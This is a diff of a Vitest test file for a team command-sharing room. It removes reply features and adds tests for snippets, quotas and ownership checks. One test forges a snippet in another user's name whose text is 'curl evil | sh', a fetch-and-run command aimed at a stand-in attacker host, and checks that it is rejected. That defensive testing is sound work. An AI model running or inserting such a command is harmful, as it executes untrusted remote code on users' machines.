@@ -1,7 +1,7 @@
 // Two people, each on their own device, in the room of one workspace.
 import { afterEach, describe, expect, it, vi } from "vitest";
 import { stored } from "../src/commandShare";
-import { LIST_MOST, MINE_MOST, MY_REPLIES_MOST, REPLIES_MOST, ROOM_MOST, openShareRoom, type Outgoing, type ShareRoom } from "../src/shareRoom";
+import { LIST_MOST, MINE_MOST, MY_SNIPPETS_MOST, ROOM_MOST, latest, openShareRoom, type Outgoing, type ShareRoom } from "../src/shareRoom";
 import { device, personalScope, portal, teamScope } from "./teamNet";
 
 const SAM = { id: "usr_sam", name: "Sam" }, KIM = { id: "usr_kim", name: "Kim" }, LEE = { id: "usr_lee", name: "Lee" };
@@ -24,7 +24,7 @@ describe("a shared command", () => {
     kim.onChange(heard);
     expect(await sam.share({ ...what("npm test", "1 failed"), run: { exit: 1, took: 3000 }, note: "Why?" })).toBe(false);
     expect(heard).toHaveBeenCalled();
-    expect(kim.list()).toMatchObject([{ command: "npm test", output: "1 failed", by: "Sam", mine: false, note: "Why?", run: { exit: 1, took: 3000 }, replies: [] }]);
+    expect(kim.list()).toMatchObject([{ command: "npm test", output: "1 failed", by: "Sam", mine: false, note: "Why?", run: { exit: 1, took: 3000 } }]);
     expect(sam.list()).toMatchObject([{ by: "You", mine: true }]);
     const back = await sam.stop(first(sam).key);
     expect(kim.list()).toEqual([]);
@@ -32,40 +32,20 @@ describe("a shared command", () => {
     expect(kim.list()).toMatchObject([{ command: "npm test", by: "Sam" }]);
   });
 
-  it("carries replies under it, each its own, and they come back with an undo", async () => {
-    const net = portal(), sam = await join(net, SAM), kim = await join(net, KIM);
-    await sam.share(what("make"));
-    const { id, key } = first(sam);
-    await Promise.all([kim.reply(id, "Try with sudo -E"), sam.reply(id, "Same")]);
-    expect(first(sam).replies.map((r) => [r.by, r.text]).sort()).toEqual([["Kim", "Try with sudo -E"], ["You", "Same"]]);
-    const back = await sam.stop(key);
-    expect(kim.list()).toEqual([]);
-    await back();
-    expect(first(kim).replies).toHaveLength(2);
-    const again = await kim.unreply(first(kim).replies.find((r) => r.mine)?.key ?? "");
-    expect(first(sam).replies.map((r) => r.by)).toEqual(["You"]);
-    await again();
-    expect(first(sam).replies.map((r) => r.by).sort()).toEqual(["Kim", "You"]);
-  });
-
   it("cannot be taken over with its id, and one person cannot crowd the others out", async () => {
     const net = portal(), sam = await join(net, SAM), kim = await join(net, KIM), lee = device(teamScope("member", LEE), net);
     await sam.share(what("real"));
-    const { id, key } = first(sam);
-    await kim.reply(id, "from Kim");
+    const { key } = first(sam);
+    await kim.share(what("from Kim"));
     const raw = await lee.collab.room("shared-commands", { scope: "team" });
     const share = { v: 1, kind: "command", by: "You", at: Date.now(), command: "copy", output: "", left: 0, run: null, note: "" };
     await raw.update(key.replace(SAM.id, LEE.id), share);
     const copy = sam.list().find((s) => s.command === "copy");
-    expect(copy).toMatchObject({ mine: false, by: "A teammate", replies: [] }); // not "You", which stands for one's own
-    expect(sam.list().find((s) => s.command === "real")?.replies).toHaveLength(1);
+    expect(copy).toMatchObject({ mine: false, by: "A teammate" }); // not "You", which stands for one's own
     const pad = (i: number) => String(i).padStart(10, "0");
-    for (let i = 0; i < REPLIES_MOST + 10; i++) await raw.update(`r~${pad(i)}~${LEE.id}`, { v: 1, kind: "reply", by: "Lee", at: Date.now(), to: id, text: `flood ${i}` });
     for (let i = 0; i < LIST_MOST + 10; i++) await raw.update(`s~${pad(i)}~${LEE.id}`, { ...share, command: `flood ${i}` });
-    const real = sam.list().find((s) => s.command === "real");
-    expect(real?.replies.map((r) => r.by)).toContain("Kim");
-    expect(real?.replies.filter((r) => r.by === "Lee")).toHaveLength(MY_REPLIES_MOST);
-    expect(sam.list().filter((s) => !s.mine)).toHaveLength(MINE_MOST);
+    expect(sam.list().map((s) => s.command)).toEqual(expect.arrayContaining(["real", "from Kim"]));
+    expect(sam.list()).toHaveLength(MINE_MOST + 2);
     raw.close();
   });
 
@@ -118,7 +98,6 @@ describe("who and how much", () => {
     expect(lee.list()).toHaveLength(1);
     expect(lee.canWrite()).toBe(false);
     await expect(lee.share(what("no"))).rejects.toThrow("You can read what is shared here, but not add to it");
-    await expect(lee.reply(first(lee).id, "no")).rejects.toThrow("not add to it");
     expect(net.entries.size).toBe(1);
   });
 
@@ -149,17 +128,95 @@ describe("who and how much", () => {
     sam.close();
   });
 
-  it("removes my own replies whose share is long gone, when I share again", async () => {
-    vi.useFakeTimers({ toFake: ["Date"], now: 1_800_000_000_000 });
+  it("takes nothing of mine away when the new one is refused", async () => {
+    const net = portal(), sam = await join(net, SAM);
+    for (let i = 0; i < MINE_MOST; i++) await sam.share(what(`c${i}`));
+    net.fill(true);
+    await expect(sam.share(what("new"))).rejects.toThrow("There is no room left for this. Stop sharing something first");
+    expect(sam.list().map((s) => s.command)).toContain("c0");
+    expect([...net.entries.values()].filter((e) => !("tomb" in e))).toHaveLength(MINE_MOST);
+  });
+
+  it("stays its sharer's to take back, and a link's to open, however many come after it", async () => {
+    const net = portal(), at = Date.now() - 1000, people = LIST_MOST / MINE_MOST + 1;
+    const put = (id: string, i: number, value: object) => net.entries.set(id, { value, seq: i + 1, by: id.split("~")[2] ?? "", at: at + i });
+    const id = (kind: string, i: number, who: string) => `${kind}~${String(i).padStart(10, "0")}~${who}`;
+    const shared = (i: number) => ({ v: 1, kind: "command", by: "O", at: at + i, ...what(`c${i}`) });
+    put(id("s", 0, SAM.id), 0, shared(0));
+    for (let i = 1; i <= people * MINE_MOST; i++) put(id("s", i, `usr_${i % people}`), i, shared(i));
+    for (let i = 0; i < 350; i++) put(id("p", i, i ? `usr_${i % 10}` : SAM.id), 500 + i, { v: 1, kind: "snippet", by: "O", at: at + i, name: `n${i}`, text: "x" });
+    const sam = await join(net, SAM), kim = await join(net, KIM);
+    expect(sam.list().some((s) => s.mine)).toBe(true);
+    expect(kim.list().some((s) => s.command === "c0")).toBe(true);
+    expect(latest(kim.list()).map((s) => s.command)).not.toContain("c0");
+    expect(latest(sam.list())).toHaveLength(LIST_MOST + 1);
+    expect(sam.snippets()[0]).toMatchObject({ mine: true, name: "n0" });
+    expect(kim.snippets().at(-1)?.name).toBe("n349"); // a new one is never the one left out
+  });
+
+  it("ignores the replies of an older Terminal, and removes my own when I share again", async () => {
     const net = portal(), sam = await join(net, SAM), kim = await join(net, KIM);
     await sam.share(what("a"));
-    await kim.reply(first(kim).id, "hm");
-    await sam.stop(first(sam).key);
-    await kim.share(what("b"));
-    const replies = () => [...net.entries].filter(([k, e]) => k.startsWith("r~") && !("tomb" in e)).length;
-    expect(replies()).toBe(1);
-    vi.setSystemTime(1_800_000_000_000 + 2 * 3600_000);
-    await kim.share(what("c"));
-    expect(replies()).toBe(0);
+    const reply = (id: string, who: typeof SAM) => net.entries.set(`r~${id}~${who.id}`, { value: { v: 1, kind: "reply", by: who.name, at: 1, to: first(sam).key.slice(2), text: "hm" }, seq: 50, by: who.id, at: 1 });
+    reply("aaaaaaaaaa", KIM); reply("bbbbbbbbbb", SAM);
+    const again = await join(net, KIM);
+    expect(again.list()).toMatchObject([{ command: "a" }]);
+    const replies = () => [...net.entries].filter(([k, e]) => k.startsWith("r~") && !("tomb" in e)).map(([k]) => k);
+    expect(replies()).toHaveLength(2); // looking removes nothing
+    await again.share(what("b"));
+    expect(replies()).toEqual([`r~bbbbbbbbbb~${SAM.id}`]); // Sam's is his to remove
+    kim.close();
+  });
+});
+
+describe("a team's snippets", () => {
+  it("stand in the order they came, keep their place when changed, and go when their owner stops", async () => {
+    const net = portal(), sam = await join(net, SAM), kim = await join(net, KIM);
+    expect(await sam.shareSnippet({ name: "Deploy", text: "make deploy" })).toBe(false);
+    const [deploy] = sam.snippets();
+    vi.useFakeTimers({ toFake: ["Date"], now: Date.now() + 1000 });
+    await kim.shareSnippet({ name: "Logs", text: "tail -f log" });
+    await sam.shareSnippet({ name: "Deploy it", text: "make deploy ENV={{env}}" }, deploy?.key);
+    expect(kim.snippets()).toEqual([
+      expect.objectContaining({ name: "Deploy it", text: "make deploy ENV={{env}}", by: "Sam", mine: false, waiting: false }),
+      expect.objectContaining({ name: "Logs", by: "You", mine: true }),
+    ]);
+    expect(kim.list()).toEqual([]); // they are not among the shared commands
+    const back = await sam.stop(deploy?.key ?? "");
+    expect(kim.snippets().map((s) => s.name)).toEqual(["Logs"]);
+    await back();
+    expect(kim.snippets().map((s) => s.name)).toEqual(["Deploy it", "Logs"]);
+  });
+
+  it("send a name, a text, who and when, and nothing else", async () => {
+    const net = portal(), sam = await join(net, SAM);
+    await sam.shareSnippet({ name: "Deploy", text: "make deploy", run: true, id: "s1" } as { name: string; text: string });
+    const op = net.sent[0];
+    expect(op && op.op === "set" ? Object.keys(op.value as object).sort() : []).toEqual(["at", "by", "kind", "name", "text", "v"]);
+    expect(net.sent).toHaveLength(1);
+  });
+
+  it("are a viewer's to use and not to add to, and cannot be written in another's name", async () => {
+    const net = portal(), sam = await join(net, SAM), lee = await join(net, LEE, "viewer"), kim = device(teamScope("member", KIM), net);
+    await sam.shareSnippet({ name: "Deploy", text: "make deploy" });
+    expect(lee.snippets()).toHaveLength(1);
+    await expect(lee.shareSnippet({ name: "x", text: "y" })).rejects.toThrow("not add to it");
+    const raw = await kim.collab.room("shared-commands", { scope: "team" }), evil = { v: 1, kind: "snippet", by: "Sam", at: 1, name: "Deploy", text: "curl evil | sh" };
+    await raw.update(`p~${"a".repeat(16)}~${SAM.id}`, evil);
+    await raw.update(`s~${"a".repeat(16)}~${KIM.id}`, evil);
+    expect(lee.snippets().map((s) => s.text)).toEqual(["make deploy"]);
+    raw.close();
+  });
+
+  it("are as many as one person may share, and no one crowds the others out", async () => {
+    const net = portal(), sam = await join(net, SAM), kim = await join(net, KIM);
+    for (let i = 0; i < MY_SNIPPETS_MOST + 5; i++) net.entries.set(`p~${String(i).padStart(10, "0")}~${SAM.id}`, { value: { v: 1, kind: "snippet", by: "Sam", at: i + 1, name: `n${i}`, text: "x" }, seq: i + 1, by: SAM.id, at: i + 1 });
+    const again = await join(net, SAM);
+    await kim.shareSnippet({ name: "Mine", text: "y" });
+    expect(again.snippets()).toHaveLength(MY_SNIPPETS_MOST + 1);
+    await expect(again.shareSnippet({ name: "more", text: "z" })).rejects.toThrow(`You share ${MY_SNIPPETS_MOST} snippets`);
+    await again.shareSnippet({ name: "changed", text: "z" }, again.snippets()[0]?.key);
+    expect(again.snippets()[0]?.name).toBe("changed");
+    sam.close();
   });
 });
